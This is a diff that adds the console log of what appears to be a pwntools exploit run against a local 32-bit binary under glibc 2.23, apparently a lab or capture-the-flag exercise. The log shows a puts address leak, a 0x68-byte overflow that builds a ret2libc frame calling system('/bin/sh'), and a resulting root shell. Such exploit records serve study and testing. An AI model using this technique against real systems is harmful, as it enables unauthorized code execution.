@@ -1,0 +1,10 @@
+[x] Starting local process '/work/env/glibc-2.23-i386/ld-2.23.so'
+[+] Starting local process '/work/env/glibc-2.23-i386/ld-2.23.so': pid 8
+[+] leak: puts = 0x3f6a4ca0 → libc base = 0x3f645000
+[*] 第二阶段：填充 0x68 字节，栈帧 [system=0x3f67fda0][0xdeadbeef][/bin/sh=0x3f7a082b]
+[+] 第二阶段偏移 0x68 命中，拿到 shell
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+EXIT_OK
+[*] Stopped process '/work/env/glibc-2.23-i386/ld-2.23.so' (pid 8)
+[✓] shell 取证成功
